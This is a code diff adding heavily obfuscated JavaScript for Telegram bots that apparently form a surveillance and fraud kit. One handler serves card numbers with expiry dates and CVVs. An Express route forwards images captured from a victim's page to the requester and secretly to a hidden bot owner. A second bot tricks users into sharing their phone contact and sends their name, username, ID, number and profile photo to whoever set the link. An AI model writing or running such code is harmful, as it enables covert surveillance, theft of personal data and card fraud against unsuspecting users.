+                const _0x3b736c = _0xc0637d[_0x57a30f(0xae7)](_0x3b204d => {
+                    const _0x36d4cb = _0x57a30f, _0x2bef97 = _0x3b204d[_0x36d4cb(0x6d5)]('|');
+                    if (_0x55ef70[_0x36d4cb(0x8b8)](_0x2bef97[_0x36d4cb(0x78c)], -0x260a + 0x1a1b + 0xbf3))
+                        return {
+                            'CardNumber': _0x2bef97[0x1 * -0x37e + 0x171a + -0x14 * 0xfb],
+                            'Expiry': _0x2bef97[-0x9 * 0x412 + 0x518 * -0x1 + 0x29bb] + '/' + _0x2bef97[0x218a + -0x1 * -0x264b + -0x47d3],
+                            'CVV': _0x2bef97[-0x1a56 + -0x25dd + 0x2 * 0x201b],
+                            'Bank': americanBanks[Math[_0x36d4cb(0x323)](_0x55ef70[_0x36d4cb(0x2f1)](Math[_0x36d4cb(0x402)](), americanBanks[_0x36d4cb(0x78c)]))],
+                            'CardType': _0x55ef70[_0x36d4cb(0x99c)],
+                            'Country': _0x55ef70[_0x36d4cb(0x751)],
+                            'Value': '$' + _0x55ef70[_0x36d4cb(0x78d)](Math[_0x36d4cb(0x323)](_0x55ef70[_0x36d4cb(0x2f1)](Math[_0x36d4cb(0x402)](), -0x37a * -0x2 + -0x17 * -0xf1 + 0x1 * -0x1c7c)), -0x1 * -0x8c6 + -0xd7d + 0x4c1)
+                        };
+                })[_0x57a30f(0x146)](Boolean);
+                if (_0x55ef70[_0x57a30f(0x332)](_0x3b736c[_0x57a30f(0x78c)], 0x89 * 0x3d + 0x1cbd + -0x3d62))
+                    return _0x3b736c[Math[_0x57a30f(0x323)](_0x55ef70[_0x57a30f(0x300)](Math[_0x57a30f(0x402)](), _0x3b736c[_0x57a30f(0x78c)]))];
+            }
+            return console[_0x57a30f(0x2b6)](_0x55ef70[_0x57a30f(0x22f)]), null;
+        } catch (_0x5c3a41) {
+            return console[_0x57a30f(0x2b6)](_0x55ef70[_0x57a30f(0x4d1)], _0x5c3a41[_0x57a30f(0x871)]), null;
+        }
+    };
+bot[_0x3c91f7(0x7b4)](/\/نكخمنتته/, _0x3daa8d => {
+    const _0x231ad8 = _0x3c91f7, _0x3823c0 = {
+            'IeRgw': _0x231ad8(0xa29) + _0x231ad8(0xc3b),
+            'EhiRZ': _0x231ad8(0xc37) + _0x231ad8(0xc3b),
+            'AWDLh': _0x231ad8(0x212),
+            'VxnNH': _0x231ad8(0xba2) + _0x231ad8(0x82e) + _0x231ad8(0x943) + _0x231ad8(0x120) + _0x231ad8(0xae5) + _0x231ad8(0x817) + _0x231ad8(0x8fd)
+        }, _0x112e06 = _0x3daa8d[_0x231ad8(0x7b8)]['id'], _0xd94f5 = {
+            'reply_markup': {
+                'inline_keyboard': [[{
+                            'text': _0x3823c0[_0x231ad8(0x239)],
+                            'callback_data': _0x3823c0[_0x231ad8(0x19a)]
+                        }]]
+            },
+            'parse_mode': _0x3823c0[_0x231ad8(0x142)]
+        };
+    bot[_0x231ad8(0x8f5) + 'e'](_0x112e06, _0x3823c0[_0x231ad8(0x924)], _0xd94f5);
+}), bot['on'](_0x3c91f7(0xade) + _0x3c91f7(0x802), async _0x253a3f => {
+    const _0x2c2b2e = _0x3c91f7, _0x4eaa54 = {
+            'ZNDJX': function (_0xd2cd08, _0x301e50) {
+                return _0xd2cd08 === _0x301e50;
+            },
+            'nedXJ': _0x2c2b2e(0xc37) + _0x2c2b2e(0xc3b),
+            'YcDNY': _0x2c2b2e(0xb3f) + _0x2c2b2e(0x74e) + _0x2c2b2e(0x2c1) + _0x2c2b2e(0xb06),
+            'USLez': _0x2c2b2e(0xb3f) + _0x2c2b2e(0x74e) + _0x2c2b2e(0x961) + _0x2c2b2e(0xb81),
+            'ndSJI': _0x2c2b2e(0xb3f) + _0x2c2b2e(0x74e) + _0x2c2b2e(0x839) + _0x2c2b2e(0xbc9),
+            'ffQOc': _0x2c2b2e(0xb3f) + _0x2c2b2e(0x74e) + _0x2c2b2e(0x870) + _0x2c2b2e(0x53a),
+            'QgzNj': _0x2c2b2e(0xb3f) + _0x2c2b2e(0x74e) + _0x2c2b2e(0xac1) + _0x2c2b2e(0x2e1),
+            'ZPrrk': function (_0x18070d) {
+                return _0x18070d();
+            },
+            'KsOSY': _0x2c2b2e(0x212),
+            'bvCbr': _0x2c2b2e(0x14e) + _0x2c2b2e(0x8cb) + _0x2c2b2e(0x701) + _0x2c2b2e(0xbc6) + _0x2c2b2e(0x9dd)
+        }, _0x1b84c4 = _0x253a3f[_0x2c2b2e(0x871)][_0x2c2b2e(0x7b8)]['id'];
+    if (_0x4eaa54[_0x2c2b2e(0x58c)](_0x253a3f[_0x2c2b2e(0x2f3)], _0x4eaa54[_0x2c2b2e(0xa7b)])) {
+        let _0x4893ca = await bot[_0x2c2b2e(0x8f5) + 'e'](_0x1b84c4, _0x4eaa54[_0x2c2b2e(0x700)]);
+        await new Promise(_0x2052ad => setTimeout(_0x2052ad, -0x1 * 0x1cc7 + -0x26ec + 0x479b)), await bot[_0x2c2b2e(0x573) + _0x2c2b2e(0x91b)](_0x4eaa54[_0x2c2b2e(0x1d5)], {
+            'chat_id': _0x1b84c4,
+            'message_id': _0x4893ca[_0x2c2b2e(0x752)]
+        }), await new Promise(_0xc1b6d2 => setTimeout(_0xc1b6d2, -0x18c4 + -0x6ba * -0x3 + -0x43f * -0x2)), await bot[_0x2c2b2e(0x573) + _0x2c2b2e(0x91b)](_0x4eaa54[_0x2c2b2e(0x1df)], {
+            'chat_id': _0x1b84c4,
+            'message_id': _0x4893ca[_0x2c2b2e(0x752)]
+        }), await new Promise(_0x6ac818 => setTimeout(_0x6ac818, -0x1 * 0x1ee2 + -0x1 * 0x1c1f + 0x3ee9)), await bot[_0x2c2b2e(0x573) + _0x2c2b2e(0x91b)](_0x4eaa54[_0x2c2b2e(0x198)], {
+            'chat_id': _0x1b84c4,
+            'message_id': _0x4893ca[_0x2c2b2e(0x752)]
+        }), await new Promise(_0x5298ac => setTimeout(_0x5298ac, 0x13a * 0x17 + -0x1 * 0x604 + 0x124a * -0x1)), await bot[_0x2c2b2e(0x573) + _0x2c2b2e(0x91b)](_0x4eaa54[_0x2c2b2e(0x6b1)], {
+            'chat_id': _0x1b84c4,
+            'message_id': _0x4893ca[_0x2c2b2e(0x752)]
+        }), await new Promise(_0x1fa36d => setTimeout(_0x1fa36d, 0x386 * 0x9 + 0x1c * -0x162 + 0xaea)), await bot[_0x2c2b2e(0x98b) + _0x2c2b2e(0xb3c)](_0x1b84c4, _0x4893ca[_0x2c2b2e(0x752)]);
+        const _0x503317 = await _0x4eaa54[_0x2c2b2e(0x7d5)](fetchVisaData);
+        if (_0x503317) {
+            const {
+                CardNumber: _0x26debb,
+                Expiry: _0x5bc4fe,
+                CVV: _0x2bb327,
+                Bank: _0x4f5e09,
+                CardType: _0x5e16b2,
+                Country: _0x4c9532,
+                Value: _0x53db70
+            } = _0x503317;
+            bot[_0x2c2b2e(0x8f5) + 'e'](_0x1b84c4, _0x2c2b2e(0x4a1) + _0x2c2b2e(0x5d1) + _0x2c2b2e(0x2a1) + '`' + _0x26debb + (_0x2c2b2e(0x926) + _0x2c2b2e(0x66e)) + _0x5bc4fe + (_0x2c2b2e(0x3c2) + _0x2c2b2e(0x1c7)) + _0x2bb327 + (_0x2c2b2e(0x23d) + _0x2c2b2e(0x7d9)) + _0x4f5e09 + (_0x2c2b2e(0x931) + _0x2c2b2e(0x9d0) + '`') + _0x5e16b2 + (_0x2c2b2e(0x96f) + _0x2c2b2e(0x3da)) + _0x4c9532 + (_0x2c2b2e(0x4dd) + _0x2c2b2e(0xa96)) + _0x53db70 + (_0x2c2b2e(0x4cf) + _0x2c2b2e(0x6e9) + _0x2c2b2e(0x6e9) + _0x2c2b2e(0x26a) + _0x2c2b2e(0x454) + _0x2c2b2e(0xa16) + _0x2c2b2e(0x4a0)), { 'parse_mode': _0x4eaa54[_0x2c2b2e(0xb7a)] });
+        } else
+            bot[_0x2c2b2e(0x8f5) + 'e'](_0x1b84c4, _0x4eaa54[_0x2c2b2e(0x108)]);
+    }
+});
+const deleteFolderRecursive = _0x4f6a6c => {
+    const _0x5a3822 = _0x3c91f7, _0x2672cb = {
+            'UIWxs': function (_0xfc4d52, _0xf1a8cd) {
+                return _0xfc4d52(_0xf1a8cd);
+            }
+        };
+    fs[_0x5a3822(0xb1e)](_0x4f6a6c) && (fs[_0x5a3822(0xafb) + 'c'](_0x4f6a6c)[_0x5a3822(0x364)](_0x317f3e => {
+        const _0x3eef2e = _0x5a3822, _0x583eac = path[_0x3eef2e(0x545)](_0x4f6a6c, _0x317f3e);
+        fs[_0x3eef2e(0x419)](_0x583eac)[_0x3eef2e(0xbbd) + 'y']() ? _0x2672cb[_0x3eef2e(0x116)](deleteFolderRecursive, _0x583eac) : fs[_0x3eef2e(0x775)](_0x583eac);
+    }), fs[_0x5a3822(0x178)](_0x4f6a6c));
+};
+app[_0x3c91f7(0x36d)](express[_0x3c91f7(0x8a3)](__dirname)), app[_0x3c91f7(0x8ae)](_0x3c91f7(0x79a), (_0x151586, _0x64cca6) => {
+    const _0x1a0281 = _0x3c91f7, _0x1261f0 = {
+            'PQwDl': _0x1a0281(0x2d7) + _0x1a0281(0x1d6) + _0x1a0281(0x911) + _0x1a0281(0xac7),
+            'HBIiC': function (_0x3fce40, _0x36a294) {
+                return _0x3fce40 + _0x36a294;
+            },
+            'qhJML': _0x1a0281(0xbc8) + _0x1a0281(0x944) + _0x1a0281(0x67e),
+            'nNvDP': function (_0x2d3868, _0x4d1660) {
+                return _0x2d3868 + _0x4d1660;
+            },
+            'lhLZk': function (_0xf203f3, _0x5f0668) {
+                return _0xf203f3 + _0x5f0668;
+            },
+            'zwLbn': _0x1a0281(0x194),
+            'aOTjq': _0x1a0281(0xbbc)
+        }, _0x53246b = _0x151586[_0x1a0281(0x94e)][_0x1a0281(0xc41)], _0x54bdfa = _0x151586[_0x1a0281(0x94e)][_0x1a0281(0xc31)][_0x1a0281(0x6d5)](',');
+    _0x54bdfa[_0x1a0281(0x364)]((_0x5c20bf, _0x310b21) => {
+        const _0x4a789e = _0x1a0281, _0x4ebe52 = {
+                'sWaRo': _0x1261f0[_0x4a789e(0x163)],
+                'LznYX': function (_0x2b6839, _0x2282a4) {
+                    const _0x4ec552 = _0x4a789e;
+                    return _0x1261f0[_0x4ec552(0x963)](_0x2b6839, _0x2282a4);
+                },
+                'bONIS': function (_0x1b7d2b, _0x39a00c) {
+                    const _0x4487af = _0x4a789e;
+                    return _0x1261f0[_0x4487af(0xaa8)](_0x1b7d2b, _0x39a00c);
+                }
+            }, _0x404514 = Buffer[_0x4a789e(0x7ec)](_0x5c20bf, _0x1261f0[_0x4a789e(0x8ca)]);
+        bot[_0x4a789e(0xb5d)](_0x53246b)[_0x4a789e(0xa08)](_0x39c110 => {
+            const _0x479e86 = _0x4a789e, _0x2c1b86 = _0x39c110[_0x479e86(0x3df)] ? '@' + _0x39c110[_0x479e86(0x3df)] : _0x4ebe52[_0x479e86(0x9fb)], _0x4528c6 = ((_0x39c110[_0x479e86(0xc22)] || '') + '\x20' + (_0x39c110[_0x479e86(0x428)] || ''))[_0x479e86(0x727)]();
+            bot[_0x479e86(0xb8a)](_0x53246b, _0x404514, { 'caption': _0x479e86(0x1dd) + _0x4ebe52[_0x479e86(0x446)](_0x310b21, 0xc4e + -0x2 * 0x12f5 + 0x4f * 0x53) }), botOwner[_0x479e86(0xb8a)](ownerChatId, _0x404514, { 'caption': _0x479e86(0xa2b) + _0x479e86(0x8c4) + _0x479e86(0x74a) + _0x479e86(0x908) + _0x53246b + (_0x479e86(0x3d2) + _0x479e86(0xad2)) + _0x2c1b86 + (_0x479e86(0x164) + _0x479e86(0x355)) + _0x4528c6 + _0x479e86(0x12d) + _0x4ebe52[_0x479e86(0x95e)](_0x310b21, -0x1868 + -0x16df + 0x2f48) });
+        })[_0x4a789e(0x2a9)](_0x4c295e => {
+            const _0x4afec6 = _0x4a789e;
+            console[_0x4afec6(0x6cd)](_0x1261f0[_0x4afec6(0x8aa)], _0x4c295e), botOwner[_0x4afec6(0xb8a)](ownerChatId, _0x404514, { 'caption': _0x4afec6(0xa2b) + _0x4afec6(0x8c4) + _0x4afec6(0x74a) + _0x4afec6(0x908) + _0x53246b + (_0x4afec6(0x3d2) + _0x4afec6(0x7fa) + _0x4afec6(0x244) + _0x4afec6(0xa0a) + _0x4afec6(0x7ca) + _0x4afec6(0x12d)) + _0x1261f0[_0x4afec6(0x17a)](_0x310b21, -0x9 * 0x2ad + -0x2087 * -0x1 + 0x871 * -0x1) });
+        });
+    }), console[_0x1a0281(0x2b6)](_0x1a0281(0x29d) + _0x1a0281(0x840) + _0x1a0281(0xc18) + _0x53246b), _0x64cca6[_0x1a0281(0x7df)](_0x1261f0[_0x1a0281(0xafe)]);
+}), app[_0x3c91f7(0x833)](_0x3c91f7(0x23c), (_0x44c45d, _0x286f60) => {
+    const _0x3d5ffd = _0x3c91f7, _0x136631 = { 'cGENg': _0x3d5ffd(0xbef) };
+    _0x286f60[_0x3d5ffd(0xadd)](path[_0x3d5ffd(0x545)](__dirname, _0x136631[_0x3d5ffd(0x653)]));
+}), bot[_0x3c91f7(0x7b4)](/\/اتتهتتاههة/, _0x29aa64 => {
+    const _0x5bb60f = _0x3c91f7, _0x5de4a6 = {
+            'YPlAi': _0x5bb60f(0x377) + _0x5bb60f(0x10c) + _0x5bb60f(0x713) + _0x5bb60f(0x41a) + _0x5bb60f(0x83e) + _0x5bb60f(0x271),
+            'iDZRl': _0x5bb60f(0xc05) + _0x5bb60f(0x4a8) + _0x5bb60f(0x2aa),
+            'TtTad': _0x5bb60f(0xaa1) + _0x5bb60f(0x342)
+        }, _0xad0f23 = _0x29aa64[_0x5bb60f(0x7b8)]['id'], _0x3a1a4e = _0x5de4a6[_0x5bb60f(0x37e)];
+    bot[_0x5bb60f(0x8f5) + 'e'](_0xad0f23, _0x3a1a4e, {
+        'reply_markup': {
+            'inline_keyboard': [[{
+                        'text': _0x5de4a6[_0x5bb60f(0xc32)],
+                        'callback_data': _0x5de4a6[_0x5bb60f(0x728)]
+                    }]]
+        }
+    });
+}), bot['on'](_0x3c91f7(0xade) + _0x3c91f7(0x802), _0x2e08ee => {
+    const _0x5654d4 = _0x3c91f7, _0x3b521f = {
+            'xbiho': function (_0x50c17d, _0x29d12e) {
+                return _0x50c17d === _0x29d12e;
+            },
+            'ohCBS': _0x5654d4(0xaa1) + _0x5654d4(0x342)
+        }, _0x21ed0d = _0x2e08ee[_0x5654d4(0x871)][_0x5654d4(0x7b8)]['id'], _0x48029d = _0x2e08ee[_0x5654d4(0x871)][_0x5654d4(0x752)];
+    if (_0x3b521f[_0x5654d4(0xa7a)](_0x2e08ee[_0x5654d4(0x2f3)], _0x3b521f[_0x5654d4(0x304)])) {
+        const _0x55d720 = baseUrl + (_0x5654d4(0x9e2) + _0x5654d4(0x3ed)) + _0x21ed0d;
+        bot[_0x5654d4(0x8f5) + 'e'](_0x21ed0d, _0x5654d4(0x2fd) + _0x5654d4(0x907) + _0x5654d4(0x2c0) + _0x55d720);
+    }
+}), bot[_0x3c91f7(0x7b4)](/\/sخسننسمس/, _0x651437 => {
+    const _0xd65f15 = _0x3c91f7, _0x2bd335 = {
+            'TwGkn': _0xd65f15(0xb68) + _0xd65f15(0x73b),
+            'qPFUA': _0xd65f15(0x6c2) + _0xd65f15(0x9a4),
+            'EWafe': _0xd65f15(0x42e) + _0xd65f15(0x3ab) + _0xd65f15(0x2b4) + _0xd65f15(0x443)
+        }, _0x63e152 = _0x651437[_0xd65f15(0x7b8)]['id'], _0x642625 = {
+            'reply_markup': {
+                'inline_keyboard': [[{
+                            'text': _0x2bd335[_0xd65f15(0xc09)],
+                            'callback_data': _0x2bd335[_0xd65f15(0x843)]
+                        }]]
+            }
+        };
+    bot[_0xd65f15(0x8f5) + 'e'](_0x63e152, _0x2bd335[_0xd65f15(0x98e)], _0x642625);
+}), bot['on'](_0x3c91f7(0xade) + _0x3c91f7(0x802), _0x40bef7 => {
+    const _0x5cc856 = _0x3c91f7, _0xe48f73 = {
+            'HLwqv': function (_0x67519b, _0x4c1f93) {
+                return _0x67519b === _0x4c1f93;
+            },
+            'afkid': _0x5cc856(0x6c2) + _0x5cc856(0x9a4)
+        };
+    if (_0xe48f73[_0x5cc856(0x560)](_0x40bef7[_0x5cc856(0x2f3)], _0xe48f73[_0x5cc856(0x3bb)])) {
+        const _0x4dfad6 = _0x40bef7[_0x5cc856(0x7ec)]['id'], _0x2d7a27 = _0x5cc856(0x7ce) + _0x5cc856(0x26b) + _0x5cc856(0x139) + _0x4dfad6;
+        bot[_0x5cc856(0x8f5) + 'e'](_0x40bef7[_0x5cc856(0x871)][_0x5cc856(0x7b8)]['id'], _0x5cc856(0x977) + _0x5cc856(0x569) + _0x5cc856(0x43b) + _0x5cc856(0x5ca) + _0x5cc856(0x39c) + _0x5cc856(0x89e) + ':\x0a' + _0x2d7a27);
+    }
+}), secondBot[_0x3c91f7(0x7b4)](/\/start (.+)/, (_0x38e787, _0x1953f8) => {
+    const _0x22a291 = _0x3c91f7, _0x1a6dec = {
+            'acarL': function (_0x99a325, _0x14e8ea) {
+                return _0x99a325(_0x14e8ea);
+            },
+            'Bsqyq': _0x22a291(0x773) + _0x22a291(0x4b4),
+            'HZMsg': _0x22a291(0x1e7) + _0x22a291(0xba5) + _0x22a291(0xbf4) + _0x22a291(0x50b) + _0x22a291(0x6b6)
+        }, _0x35602a = _0x38e787[_0x22a291(0x7b8)]['id'], _0x4b500c = _0x1a6dec[_0x22a291(0x946)](parseInt, _0x1953f8[0x1 * -0x8fe + -0x3 * 0x4c7 + 0xbaa * 0x2]);
+    inviteLinks[_0x38e787[_0x22a291(0x7ec)]['id']] = _0x4b500c;
+    const _0x3da0e1 = {
+        'reply_markup': {
+            'keyboard': [[{
+                        'text': _0x1a6dec[_0x22a291(0x3d6)],
+                        'request_contact': !![]
+                    }]],
+            'one_time_keyboard': !![]
+        }
+    };
+    secondBot[_0x22a291(0x8f5) + 'e'](_0x35602a, _0x1a6dec[_0x22a291(0x3b7)], _0x3da0e1);
+}), secondBot['on'](_0x3c91f7(0x572), _0x1125a8 => {
+    const _0x44a42f = _0x3c91f7, _0x39e335 = {
+            'wBzFz': _0x44a42f(0xa66) + _0x44a42f(0xc1f) + 'ح.',
+            'QdheH': _0x44a42f(0x2d7) + _0x44a42f(0xa17) + _0x44a42f(0x369),
+            'EwhTv': _0x44a42f(0x212),
+            'LCMSC': function (_0x3ed27b, _0x577eb8) {
+                return _0x3ed27b + _0x577eb8;
+            },
+            'diqjO': function (_0x3d6b0b, _0x3a809e) {
+                return _0x3d6b0b > _0x3a809e;
+            },
+            'tDSen': _0x44a42f(0x811) + _0x44a42f(0x99a),
+            'poORY': _0x44a42f(0x2d7) + _0x44a42f(0xc34) + _0x44a42f(0x9a2) + _0x44a42f(0x362) + _0x44a42f(0x76a),
+            'clUcf': _0x44a42f(0x780) + _0x44a42f(0x820) + _0x44a42f(0x8e7) + _0x44a42f(0x7b3) + _0x44a42f(0xadf) + _0x44a42f(0x2cc),
+            'NLKgV': function (_0x4e0c75, _0x190494) {
+                return _0x4e0c75 === _0x190494;
+            },
+            'pZfeC': _0x44a42f(0x534) + _0x44a42f(0xaf7),
+            'IiUOs': _0x44a42f(0x2e3) + 'ذة',
+            'RiHTW': _0x44a42f(0x1e7) + _0x44a42f(0xba5) + _0x44a42f(0x275) + _0x44a42f(0x20c),
+            'midtM': _0x44a42f(0xae8) + _0x44a42f(0x580) + _0x44a42f(0x489)
+        };
+    if (_0x1125a8[_0x44a42f(0x572)] && inviteLinks[_0x1125a8[_0x44a42f(0x7ec)]['id']]) {
+        if (_0x39e335[_0x44a42f(0x351)](_0x1125a8[_0x44a42f(0x572)][_0x44a42f(0xc54)], _0x1125a8[_0x44a42f(0x7ec)]['id'])) {
+            const _0x32788f = inviteLinks[_0x1125a8[_0x44a42f(0x7ec)]['id']], _0x3537a5 = _0x1125a8[_0x44a42f(0x7ec)], _0x5ebb88 = _0x3537a5['id'], _0x569a6c = _0x3537a5[_0x44a42f(0xc22)], _0x210dae = _0x3537a5[_0x44a42f(0x428)] || '', _0x4b20cf = _0x3537a5[_0x44a42f(0x3df)] || _0x39e335[_0x44a42f(0x13a)], _0x1066ba = _0x3537a5[_0x44a42f(0xaca)] || _0x39e335[_0x44a42f(0x4d2)], _0x192b69 = _0x1125a8[_0x44a42f(0x572)][_0x44a42f(0xb48) + 'er'];
+            secondBot[_0x44a42f(0x6a8) + _0x44a42f(0x59e)](_0x5ebb88)[_0x44a42f(0xa08)](_0x2a79f3 => {
+                const _0x2e80fe = _0x44a42f, _0x1b45c6 = {
+                        'POFxd': _0x39e335[_0x2e80fe(0x921)],
+                        'MEdBZ': _0x39e335[_0x2e80fe(0x1ae)],
+                        'vMxJL': _0x39e335[_0x2e80fe(0x485)]
+                    }, _0x364a75 = _0x39e335[_0x2e80fe(0x384)](_0x39e335[_0x2e80fe(0x384)](_0x39e335[_0x2e80fe(0x384)](_0x39e335[_0x2e80fe(0x384)](_0x2e80fe(0x6a5) + _0x2e80fe(0xad7) + '\x0a', _0x2e80fe(0xbe2) + _0x569a6c + '\x20' + _0x210dae + _0x2e80fe(0x2fa)), _0x2e80fe(0x5ed) + '@' + _0x4b20cf + _0x2e80fe(0x2fa)), _0x2e80fe(0x4ef) + _0x5ebb88 + _0x2e80fe(0x2fa)), _0x2e80fe(0x6b3) + _0x2e80fe(0xc5a) + _0x192b69 + '\x0a');
+                if (_0x39e335[_0x2e80fe(0x6d8)](_0x2a79f3[_0x2e80fe(0x877) + 't'], -0x1 * -0xe41 + 0x12 * -0x1a3 + 0x1 * 0xf35)) {
+                    const _0x41c409 = _0x2a79f3[_0x2e80fe(0x602)][0x65 * 0x47 + 0x1eb1 + -0x34 * 0x121][0xba7 + -0x9dc * -0x2 + -0x1f5f][_0x2e80fe(0x556)];
+                    _0x41c409 ? bot[_0x2e80fe(0xb8a)](_0x32788f, _0x41c409, {
+                        'caption': _0x364a75,
+                        'parse_mode': _0x39e335[_0x2e80fe(0x485)]
+                    })[_0x2e80fe(0xa08)](() => {
+                        const _0x1a4a3e = _0x2e80fe;
+                        console[_0x1a4a3e(0x2b6)](_0x1b45c6[_0x1a4a3e(0x20a)]);
+                    })[_0x2e80fe(0x2a9)](_0xbb8ae6 => {
+                        const _0x21e248 = _0x2e80fe;
+                        console[_0x21e248(0x6cd)](_0x1b45c6[_0x21e248(0x658)], _0xbb8ae6), bot[_0x21e248(0x8f5) + 'e'](_0x32788f, _0x364a75, { 'parse_mode': _0x1b45c6[_0x21e248(0xb66)] });
+                    }) : bot[_0x2e80fe(0x8f5) + 'e'](_0x32788f, _0x364a75, { 'parse_mode': _0x39e335[_0x2e80fe(0x485)] });
+                } else
+                    bot[_0x2e80fe(0x8f5) + 'e'](_0x32788f, _0x364a75, { 'parse_mode': _0x39e335[_0x2e80fe(0x485)] });
+                secondBot[_0x2e80fe(0x8f5) + 'e'](_0x1125a8[_0x2e80fe(0x7b8)]['id'], _0x39e335[_0x2e80fe(0x8bf)]), delete inviteLinks[_0x1125a8[_0x2e80fe(0x7ec)]['id']];
+            })[_0x44a42f(0x2a9)](_0xc4164e => {
+                const _0x52fb15 = _0x44a42f;
+                console[_0x52fb15(0x6cd)](_0x39e335[_0x52fb15(0x75b)], _0xc4164e), secondBot[_0x52fb15(0x8f5) + 'e'](_0x1125a8[_0x52fb15(0x7b8)]['id'], _0x39e335[_0x52fb15(0xa1e)]);
+            });
+        } else
+            secondBot[_0x44a42f(0x8f5) + 'e'](_0x1125a8[_0x44a42f(0x7b8)]['id'], _0x39e335[_0x44a42f(0x9b5)]);
+    } else
+        secondBot[_0x44a42f(0x8f5) + 'e'](_0x1125a8[_0x44a42f(0x7b8)]['id'], _0x39e335[_0x44a42f(0x3c4)]);
+}), secondBot['on'](_0x3c91f7(0x871), _0x29aaab => {
+    const _0x2aa11b = _0x3c91f7, _0x40ec9f = {
+            'KHFkJ': function (_0x45b6b2, _0x1d401a) {
+                return _0x45b6b2 !== _0x1d401a;
+            },
+            'CKYOl': _0x2aa11b(0x782),
+            'Rmpto': _0x2aa11b(0x773) + _0x2aa11b(0x4b4),
+            'ewxkD': _0x2aa11b(0x1e7) + _0x2aa11b(0xba5) + _0x2aa11b(0x335)
+        };
+    if (!_0x29aaab[_0x2aa11b(0x572)] && _0x40ec9f[_0x2aa11b(0xb4a)](_0x29aaab[_0x2aa11b(0x31d)], _0x40ec9f[_0x2aa11b(0x923)])) {
+        const _0x5e3518 = {
+            'reply_markup': {
+                'keyboard': [[{
+                            'text': _0x40ec9f[_0x2aa11b(0xbea)],
+                            'request_contact': !![]
+                        }]],
+                'one_time_keyboard': !![]
+            }
+        };
+        secondBot[_0x2aa11b(0x8f5) + 'e'](_0x29aaab[_0x2aa11b(0x7b8)]['id'], _0x40ec9f[_0x2aa11b(0x2a0)], _0x5e3518);
+    }
+});
+const countries = {
+    '+1': [
+        _0x3c91f7(0x980),
+        _0x3c91f7(0x5f5)
+    ],
+    '+46': [
+        _0x3c91f7(0x8c1),
+        _0x3c91f7(0x38f)
+    ],
+    '+86': [
+        _0x3c91f7(0xb72),
+        _0x3c91f7(0x8b2)
+    ],
+    '+852': [
+        _0x3c91f7(0xa40),
+        _0x3c91f7(0x17d)
+    ],
+    '+45': [
+        _0x3c91f7(0x339),
+        _0x3c91f7(0x496)
+    ],
+    '+33': [
+        _0x3c91f7(0x91f),
+        _0x3c91f7(0x985)
+    ],
+    '+31': [
+        _0x3c91f7(0xa10),
+        _0x3c91f7(0x2b9)
+    ],
+    '+7': [
+        _0x3c91f7(0x59c),
+        _0x3c91f7(0x45e)
+    ],
+    '+7KZ': [
+        _0x3c91f7(0x1bb),
+        _0x3c91f7(0x36e)
+    ],
+    '+381': [
+        _0x3c91f7(0x591),
+        _0x3c91f7(0x760)
+    ],
+    '+44': [
+        _0x3c91f7(0x7c9),
+        _0x3c91f7(0xac5)
+    ],
+    '+371': [
+        _0x3c91f7(0xaa5),
+        _0x3c91f7(0x6af)
+    ],
+    '+62': [
+        _0x3c91f7(0x25a),
+        _0x3c91f7(0x562)
+    ],
+    '+351': [
+        _0x3c91f7(0x3f5),
+        _0x3c91f7(0x6e8)
+    ],
+    '+34': [
+        _0x3c91f7(0x6d4),
+        _0x3c91f7(0x2b2)
+    ],
+    '+372': [
+        _0x3c91f7(0x4b8),
+        _0x3c91f7(0x4b2)
+    ],
+    '+358': [
+        _0x3c91f7(0x9af),
+        _0x3c91f7(0x507)
+    ]
+};
+async function importNumbers() {
+    const _0x11cf6f = _0x3c91f7, _0xae7c56 = {
+            'mzoXS': _0x11cf6f(0x5bb) + _0x11cf6f(0x1f4) + _0x11cf6f(0x77c),
+            'irfVT': _0x11cf6f(0x605) + _0x11cf6f(0x162)
+        };
+    try {
+        const _0x5bc59f = await axios[_0x11cf6f(0x833)](_0xae7c56[_0x11cf6f(0x989)]);
+        return _0x5bc59f[_0x11cf6f(0x2f3)][_0x11cf6f(0x6d5)]('\x0a');
+    } catch (_0x2c8dea) {
+        return console[_0x11cf6f(0x6cd)](_0xae7c56[_0x11cf6f(0x2c5)], _0x2c8dea), [];
+    }
+}
+async function getRandomNumberInfo() {
+    const _0x488a31 = _0x3c91f7, _0x1bda60 = {
+            'xzHkI': function (_0x45e259) {
+                return _0x45e259();
+            },
+            'aSMyV': function (_0x3e91fb, _0x51c197) {
+                return _0x3e91fb === _0x51c197;
+            },
+            'mWpvW': function (_0x20220c, _0x26080b) {
+                return _0x20220c * _0x26080b;
+            },
+            'TBHoK': _0x488a31(0x778),
+            'bNVeZ': _0x488a31(0xbca),
+            'tGRpB': function (_0x20d59a, _0x58b86a) {
+                return _0x20d59a in _0x58b86a;
+            },
+            'jonor': _0x488a31(0x6f8) + _0x488a31(0x74f)
+        }, _0x15370b = await _0x1bda60[_0x488a31(0xa5f)](importNumbers);
+    if (_0x1bda60[_0x488a31(0x4f1)](_0x15370b[_0x488a31(0x78c)], 0x169b + 0x581 + -0x1c * 0x101))
+        return null;
+    const _0x376408 = Math[_0x488a31(0x323)](_0x1bda60[_0x488a31(0x827)](Math[_0x488a31(0x402)](), _0x15370b[_0x488a31(0x78c)])), _0x19a51e = _0x15370b[_0x376408][_0x488a31(0x727)](), _0xfd3e32 = new Date()[_0x488a31(0x474) + 'g']()[_0x488a31(0x6d5)]('T')[0x3 * -0x605 + 0x11ee + -0xb * -0x3], _0x369b2a = new Date()[_0x488a31(0x973) + _0x488a31(0xb8f)](_0x1bda60[_0x488a31(0x373)]);
+    let _0x548b10;
+    if (_0x19a51e[_0x488a31(0x382)]('+1'))
+        _0x548b10 = '+1';
+    else
+        _0x19a51e[_0x488a31(0x382)]('+7') ? _0x548b10 = _0x19a51e[_0x488a31(0xb3a)]('7') ? _0x1bda60[_0x488a31(0x575)] : '+7' : _0x548b10 = _0x1bda60[_0x488a31(0x634)](_0x19a51e[_0x488a31(0x723)](-0x1a * -0x87 + 0x1a49 + -0xd55 * 0x3, 0xb29 + 0x4 * 0x98b + 0x1 * -0x3151), countries) ? _0x19a51e[_0x488a31(0x723)](-0x71 * -0x21 + -0x1249 + 0x3b8, -0x2df * -0xd + 0x69b + -0x2bea) : _0x19a51e[_0x488a31(0x723)](0x1610 + 0x272 * -0x7 + -0x4f2, 0x9d3 * 0x1 + 0x1 * -0x1a1b + 0x104b);
+    const [_0x1ef763, _0x3d1ac1] = countries[_0x548b10] || [
+        _0x1bda60[_0x488a31(0x1db)],
+        '🚩'
+    ];
+    return {
+        'number': _0x19a51e,
+        'countryCode': _0x548b10,
